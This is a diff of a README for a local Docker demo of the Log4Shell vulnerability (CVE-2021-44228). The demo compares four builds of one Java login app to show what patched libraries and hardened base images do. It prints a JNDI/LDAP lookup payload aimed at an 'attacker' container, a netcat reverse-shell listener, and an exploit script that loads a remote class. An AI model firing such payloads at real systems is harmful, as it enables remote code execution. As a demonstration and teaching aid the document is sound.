@@ -1,30 +1,133 @@
-# Chainguard Log4Shell Demo — before & after
+# Chainguard Log4Shell demo — before & after
 
-A self-contained, local demo that shows **Chainguard's value in one sitting**:
-take an ordinary Java login app, run it on an old base image with a vulnerable
-Log4j, pop a **remote shell** via Log4Shell (CVE-2021-44228), then rebuild the
-**exact same app** on a Chainguard image and watch the attack — and ~400 CVEs —
-disappear.
+A self-contained, local demo for a sales conversation. It uses the famous
+**Log4Shell** vulnerability (CVE-2021-44228) as a hook everyone recognises, then
+builds the **same application** four different ways to show, honestly, **what a
+hardened base image does and does not do** — and where Chainguard's real value sits.
 
-> **What this proves to a customer:** the application code is correct and
-> unchanged. The risk lived in the **base image** and a **dependency**. That is
-> precisely what Chainguard images remove.
+Everything runs in Docker on a laptop. No cloud; the Internet is only needed the
+first time you build the images.
 
-Everything runs in Docker on a laptop. No cloud, no Internet needed at demo time
-(only when first building the images).
+> **Great Demo note.** This README is ordered for a live demo: the **headline
+> first**, then the **90-second live hit**, then the **honest comparison**, and
+> only then the mechanics. Show the top; go deeper *only if they ask*.
 
 ---
 
-## TL;DR (the 90-second version)
+## 1. The headline (lead with this)
+
+Same Java login app, built four ways. Only the **base image** and the **Log4j
+version** change — the application source is identical and correct.
+
+| # | Build | Base image | Log4j | Attack result | Scanner still flags Log4Shell? |
+|---|-------|-----------|-------|---------------|-------------------------------|
+| 1 | **Legacy** | `openjdk:8u181` (2018, EOL) | 2.14.1 | **Remote shell (RCE)** | Yes |
+| 2 | **Current upstream** | `eclipse-temurin:8-jre` | 2.17.1 | No shell | No |
+| 3 | **CG base, old library** | `cgr.dev/chainguard/jre` | 2.14.1 | No shell, **but callout fires** | **Yes** |
+| 4 | **Chainguard, done right** | `cgr.dev/chainguard/jre` | 2.17.1 | No shell | No |
+
+**The one sentence:** *Patching the library is what stops the Log4Shell RCE
+(variant 2). Chainguard's value is everything around that — a minimal, nonroot,
+~0-CVE base (4), and the fact that a hardened base alone does **not** fix a
+vulnerable dependency (3). That's the bridge from Containers to Libraries and
+policy.*
+
+> **Be honest about variant 2.** A team that simply keeps its base image and
+> dependencies current already closes the RCE. If your pitch is "Chainguard
+> stopped Log4Shell," a Chainguard SE will push back. The real story is standing
+> risk, attack surface, remediation load and supply-chain trust — not one CVE.
+
+---
+
+## 2. The 90-second live hit
+
+Minimum to land the "this is real" moment. Two terminals in this folder:
+**A** (shell catcher), **B** (everything else).
 
 ```bash
-docker compose up -d --build        # 1. start vulnerable app, hardened app, attacker
-./scripts/exploit.sh                # 2. attack the VULNERABLE app  -> RCE
-docker compose exec vulnerable-app cat /tmp/pwned   # 3. proof: code ran on the server
-./scripts/scan.sh                   # 4. scan both images -> ~408 CVEs (103 crit+high) vs ~8 (0 crit+high)
-./scripts/exploit.sh http://localhost:8081          # 5. same attack on HARDENED app -> nothing
-docker compose down                 # 6. clean up
+# Terminal B — build & start (first run pulls images + compiles marshalsec)
+docker compose up -d --build
 ```
+```bash
+# Terminal A — open the attacker's shell catcher (blocks, waiting)
+docker compose exec attacker nc -lvnp 4444
+```
+```bash
+# Terminal B — fire the exploit at the LEGACY app (8080)
+./scripts/exploit.sh
+```
+Terminal A springs to life with a shell **inside the victim container**:
+```sh
+id ; hostname ; cat /etc/os-release ; exit
+```
+Backup proof (always works, even if the shell didn't catch):
+```bash
+docker compose exec vulnerable-app cat /tmp/pwned
+# PWNED via Log4Shell (CVE-2021-44228) on <host> as uid=0(root) ...
+```
+
+"That's remote code execution from a single login field. Now let's look at why —
+and what actually fixes it."
+
+---
+
+## 3. The honest comparison (the substance)
+
+Scan all four builds and read the result as a story:
+
+```bash
+./scripts/scan.sh
+```
+
+What to point at, in order:
+
+1. **Variant 1 → 2 is what closes the RCE.** Going from the 2018 EOL base +
+   Log4j 2.14.1 to a current Temurin + Log4j 2.17.1 removes Log4Shell. No
+   Chainguard yet. Say so.
+2. **Variant 3 is the teaching moment.** A Chainguard **base image** with the
+   **old** Log4j 2.14.1 still bundled: the scanner **still flags CVE-2021-44228**,
+   and the JNDI/LDAP **callout still fires** (watch the attacker's LDAP log) —
+   outbound SSRF / data egress from one form field. The modern JVM blocks the
+   remote-class load, so you shouldn't get a shell, but the dependency is still a
+   live liability. **A hardened base image does not fix a vulnerable dependency.**
+3. **Variant 4 is Chainguard done right.** Minimal, nonroot, far fewer packages,
+   ~0 scanner CVEs — *and* the patched library. This is where "less remediation,
+   smaller attack surface, trusted build" becomes concrete.
+
+Fire the exploit at variant 3 to make the point live:
+```bash
+./scripts/exploit.sh http://localhost:8083     # CG base + old log4j
+docker compose logs attacker | tail             # LDAP callout IS logged
+docker compose exec cgbase-app ls /tmp/pwned     # expect: no such file (no RCE)
+```
+And confirm variant 4 is clean:
+```bash
+./scripts/exploit.sh http://localhost:8081     # CG full
+docker compose logs attacker | tail             # no new callout (patched log4j)
+```
+
+> **Verify before you present.** Variant 3's "callout yes, shell no" depends on
+> the Chainguard JRE's JVM defaulting `trustURLCodebase=false` (true for all
+> modern JDKs). Run it once on your machine and confirm what the attacker log and
+> `/tmp/pwned` actually show on *your* CG image version. Don't claim behaviour you
+> haven't seen.
+
+---
+
+## 4. The SE framing (tie it to the platform)
+
+- **Containers** remove the OS/base attack surface — variants 2→4 shrink packages
+  and CVEs.
+- **Libraries + dependency policy** are what variant 3 is crying out for: the
+  vulnerable component is still there until you control where dependencies come
+  from and gate them. This is the hand-off to a hardened-libraries + policy
+  conversation.
+- **Signing / SBOM / provenance** answer "who built this and from what" once the
+  surface is minimal.
+
+Chainguard reduces **standing risk and remediation load across the whole supply
+chain**. It is not a magic bullet that retroactively fixes a CVE your patched
+library already fixed — and saying so builds more credibility than "0 CVEs!".
 
 ---
 
@@ -32,158 +135,73 @@ docker compose down                 # 6. clean up
 
 | Component | What it is |
 |-----------|------------|
-| `vulnerable/` | **Before** image: `openjdk:8u181` (EOL) + **Log4j 2.14.1**. Exploitable. |
-| `hardened/`   | **After** image: `cgr.dev/chainguard/jre` + **Log4j 2.17.1**. Safe. |
-| `app/`        | The single Java login app. **Identical** source for both images. |
+| `vulnerable/` | **Variant 1.** `openjdk:8u181` (EOL) + Log4j 2.14.1. Exploitable. |
+| `upstream/`   | **Variant 2.** `eclipse-temurin:8-jre` + Log4j 2.17.1. Honest baseline. |
+| `cgbase-oldlog4j/` | **Variant 3.** Chainguard JRE + Log4j 2.14.1. Base ≠ dependency. |
+| `hardened/`   | **Variant 4.** Chainguard JRE + Log4j 2.17.1. Minimal + patched. |
+| `app/`        | The single Java login app. **Identical** source for all four. |
 | `attacker/`   | Helper container: LDAP referral server + HTTP payload server + shell catcher. |
-| `scripts/`    | `exploit.sh` (fire the attack), `scan.sh` (CVE comparison). |
-| `COMMANDS.md` | Every command for the full demo, step by step (mirrors the runbook). |
+| `scripts/`    | `exploit.sh` (fire the attack), `scan.sh` (CVE comparison across all four). |
+| `COMMANDS.md` | Every command for the full demo, step by step. |
 | `scans/`      | `SAMPLE-comparison.md` — captured numbers; run `scan.sh` for live ones. |
 
-Ports when running: vulnerable app `http://localhost:8080`, hardened app
-`http://localhost:8081`.
+Ports when running: legacy `:8080`, hardened `:8081`, upstream `:8082`,
+CG-base+old-log4j `:8083`.
+
+To run only the headline before/after (skip the two comparison builds):
+```bash
+docker compose up -d --build vulnerable-app hardened-app attacker
+```
 
 ---
 
 ## Prerequisites
 
-- **Docker** with Compose v2 (`docker compose`, not `docker-compose`). Docker Desktop is fine.
+- **Docker** with Compose v2 (`docker compose`). Docker Desktop is fine.
 - A CVE scanner — **grype** (recommended) or **trivy**. Install grype:
   ```bash
   curl -sSfL https://raw.githubusercontent.com/anchore/grype/main/install.sh | sh -s -- -b /usr/local/bin
   ```
-- First build pulls base images and compiles marshalsec, so allow a few minutes
-  and an Internet connection **once**. After that it runs offline.
-
----
-
-## The live runbook (what to do in front of a customer)
-
-Open **two terminals** in this folder. Terminal **A** will hold a shell on the
-victim; Terminal **B** is where you type commands.
-
-### 0. Build & start everything — *Terminal B*
-```bash
-docker compose up -d --build
-```
-Wait until `docker compose ps` shows all three services up. Browse to
-<http://localhost:8080> and show the plain **login page**. "Normal app, nothing
-special — it just logs each login attempt, like every app does."
-
-### 1. Open a shell catcher on the attacker — *Terminal A*
-```bash
-docker compose exec attacker nc -lvnp 4444
-```
-This blocks, waiting. "This is the attacker's listener. Right now, nothing."
-
-### 2. Fire the exploit at the vulnerable app — *Terminal B*
-```bash
-./scripts/exploit.sh
-```
-This submits `${jndi:ldap://attacker:1389/Exploit}` as the **username** (and the
-User-Agent). The app logs it; Log4j 2.14.1 resolves the lookup, fetches the
-attacker's Java class, and runs it.
-
-### 3. You now have a shell — *Terminal A*
-The listener springs to life with a `#`/`$` prompt **inside the victim
-container**. Type:
-```sh
-id
-hostname
-cat /etc/os-release
-```
-"That's remote code execution from a single login form field. I'm now running
-commands on your server." (Type `exit` to drop the shell.)
-
-> **Backup proof** (always works, even if the shell didn't catch): in Terminal B
-> ```bash
-> docker compose exec vulnerable-app cat /tmp/pwned
-> # PWNED via Log4Shell (CVE-2021-44228) on <host> as uid=0(root) ...
-> ```
-
-### 4. Show *why* — scan the image — *Terminal B*
-```bash
-./scripts/scan.sh
-```
-The SUMMARY at the bottom prints the headline: **~408 total / 103 critical+high**
-for the vulnerable image. Point at **CVE-2021-44228 (Critical)** in the log4j-core
-rows — the script passes `--by-cve` so the real Log4Shell CVE shows in plaintext
-rather than its GHSA alias. "This is what you ship when you build on whatever base
-image was handy."
-
-### 5. The fix: rebuild on Chainguard
-The hardened image is already built from the **same `app/` source** — only
-`hardened/Dockerfile` differs (Chainguard base + Log4j 2.17.1). Show the scan
-result for the hardened image (it is in the step 4 output, or re-run it):
-```bash
-grype login-demo:hardened --by-cve
-```
-**0 critical, 0 high** (down from 103), total drops from ~408 to ~8 — same
-application. Any residual low/medium are OS-library noise, not an exploitable path.
-
-### 6. Same attack, hardened app — *Terminal B*
-```bash
-./scripts/exploit.sh http://localhost:8081
-```
-Check Terminal A: **no shell**. Check the backup proof:
-```bash
-docker compose exec hardened-app ls /tmp/pwned    # No such file
-```
-"Identical attack. Nothing happens. The JNDI lookup feature that made this
-possible doesn't exist in patched Log4j, and the image has no CVEs to stand on."
-
-### 7. Clean up
-```bash
-docker compose down
-```
-
----
-
-## The slide in one table
-
-| | Before | After (Chainguard) |
-|---|---|---|
-| Base image | `openjdk:8u181` (years EOL) | `cgr.dev/chainguard/jre` |
-| Log4j | 2.14.1 | 2.17.1 |
-| **Critical + High CVEs** | **~103** | **0** |
-| Total known CVEs | **~408** | **~8** (low/medium OS noise) |
-| Log4Shell | **RCE / shell** | **Attack fails** |
-| App code | *unchanged* | *unchanged* |
-
-> Numbers from a real grype run; they drift with DB updates. The headline is the
-> **critical/high count going to zero** and Log4Shell no longer firing.
-
-**Message:** you didn't fix your code — there was nothing wrong with it. You
-changed where you build. Chainguard gives you minimal, nonroot, CVE-free base
-images and current, patched components, so the same app ships without the
-baggage that attackers live on.
+- First build pulls base images (including `cgr.dev/chainguard/jre:latest`) and
+  compiles marshalsec, so allow a few minutes and an Internet connection **once**.
+  After that it runs offline.
 
 ---
 
 ## How the exploit works (for the technical buyer)
 
-1. The login form logs the username with Log4j 2.14.1.
-2. Log4j evaluates `${...}` **lookups inside the message** (on by default in that version).
-3. `${jndi:ldap://attacker:1389/Exploit}` makes the JVM do a JNDI/LDAP lookup.
-4. The attacker's LDAP server (marshalsec) returns a **reference** to a remote class.
-5. The old JVM (pre-8u191) trusts the remote codebase, downloads `Exploit.class`
-   over HTTP, and instantiates it → **arbitrary code runs** → reverse shell.
+1. The login form logs the username with Log4j. Versions **before 2.15** evaluate
+   `${...}` **lookups inside the message** by default.
+2. `${jndi:ldap://attacker:1389/Exploit}` makes the JVM do a JNDI/LDAP lookup.
+3. The attacker's LDAP server (marshalsec) returns a **reference** to a remote class.
+4. A JVM that trusts the remote codebase (**pre-8u191 default**, or the trust
+   flags set explicitly) downloads `Exploit.class` over HTTP and instantiates it
+   → **arbitrary code runs** → reverse shell.
 
-The hardened app breaks this at steps 2–5: patched Log4j removed message
-lookups, and the Chainguard image carries no vulnerable base-layer packages.
+Two independent things break this chain, and the demo separates them:
+
+- **Patched Log4j (≥ 2.16 / 2.17.1)** removes step 1 — no lookup, no callout.
+  (variants 2 and 4)
+- **A modern JVM** (`trustURLCodebase=false`) breaks step 4 — the callout still
+  happens, but no remote class loads, so no shell. (variant 3)
+
+The legacy image (variant 1) sets the trust flags explicitly so the full RCE is
+reliable for the demo; see `vulnerable/Dockerfile`.
 
 ---
 
 ## Troubleshooting
 
-- **`docker compose` not found** → you have the old standalone binary; use
-  `docker-compose` or upgrade Docker Desktop.
-- **No shell in Terminal A** → make sure you started the listener (step 1)
-  *before* firing the exploit, and that you attacked `:8080`. The `/tmp/pwned`
-  proof works regardless.
-- **Scan says grype/trivy missing** → install grype (see Prerequisites).
+- **`docker compose` not found** → old standalone binary; use `docker-compose`
+  or upgrade Docker Desktop.
+- **No shell in Terminal A** → start the listener (`nc -lvnp 4444`) *before*
+  firing the exploit, and attack `:8080`. The `/tmp/pwned` proof works regardless.
 - **Chainguard image won't pull** → `cgr.dev/chainguard/jre:latest` is public; if
-  your network blocks it, any patched JRE base image makes the same point.
+  your network blocks it, variants 3 and 4 won't build. Variants 1 and 2 still
+  make the "patch the library" point on their own.
+- **Scan says grype/trivy missing** → install grype (see Prerequisites).
+- **Variant 3 gave a shell on your machine** → your CG JRE build allowed remote
+  codebase loading; do not present "no shell" for it. Report what you saw.
 - **Reset between runs** → `docker compose down && docker compose up -d --build`.
 
 ---
